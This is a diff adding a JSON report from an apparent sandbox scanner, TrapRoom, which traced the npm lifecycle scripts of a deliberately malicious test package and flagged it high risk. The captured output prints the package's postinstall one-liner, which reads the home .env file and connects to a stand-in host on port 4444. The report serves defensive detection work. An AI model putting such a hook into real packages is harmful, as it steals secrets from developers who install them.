@@ -1,0 +1,179 @@
+{
+  "tool": "TrapRoom",
+  "mode": "npm",
+  "target": "/src",
+  "verdict": "VERDICT: HIGH RISK - opened decoy files and tried to connect out",
+  "incomplete": false,
+  "failed_steps": [],
+  "steps_run": [
+    "preinstall",
+    "install",
+    "postinstall",
+    "prepare",
+    "start"
+  ],
+  "duration_seconds": 10.388,
+  "events": [
+    {
+      "time": "2026-12-27T18:49:49.684583Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:49.691590Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:50.760319Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:50.771895Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    },
+    {
+      "time": "2026-12-27T18:49:51.234402Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:51.240150Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:56.535156Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:56.753642Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:56.762066Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:57.480054Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:57.489726Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    },
+    {
+      "time": "2026-12-27T18:49:57.608122Z",
+      "step": "postinstall",
+      "type": "file",
+      "target": ".env"
+    },
+    {
+      "time": "2026-12-27T18:49:57.612185Z",
+      "step": "postinstall",
+      "type": "network",
+      "target": "192.0.2.1 port 4444"
+    },
+    {
+      "time": "2026-12-27T18:49:58.177977Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:58.183163Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:58.839311Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:58.848353Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    },
+    {
+      "time": "2026-12-27T18:49:59.052033Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:59.057487Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:59.714849Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-27T18:49:59.734532Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    }
+  ],
+  "sample_output": {
+    "stdout": "\n> npm-bad-postinstall@1.0.0 preinstall\n> node -e \"console.log('preinstall')\"\n\npreinstall\n\nup to date in 4s\ninstall\n\n> npm-bad-postinstall@1.0.0 postinstall\n> node -e \"const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n\n> npm-bad-postinstall@1.0.0 prepare\n> node -e \"console.log('prepare')\"\n\nprepare\n\n> npm-bad-postinstall@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
+    "stderr": ""
+  },
+  "untraced": [],
+  "limitations": [
+    "The sample and TrapRoom run as the same user (dev), so a hostile sample can change or delete the trace log or temp files.",
+    "TrapRoom cannot prove the trace log was not changed.",
+    "Only openat, execve, connect and sendto syscalls are traced.",
+    "The container has no network, so only connection tries are recorded.",
+    "Only preinstall, install and postinstall scripts of one level of file: dependencies are run.",
+    "A nested file: dependency (a file: dependency that has its own file: dependencies) is not traced. A run with one is INCOMPLETE.",
+    "In command mode, a non-zero exit code makes the run INCOMPLETE, even when no sign was seen.",
+    "A local dependency given as a tarball is not traced, so such a run is INCOMPLETE.",
+    "Programs that npm or TrapRoom start are marked source npm; other programs are marked source project. This is a label by order, not a proof of who started what."
+  ]
+}
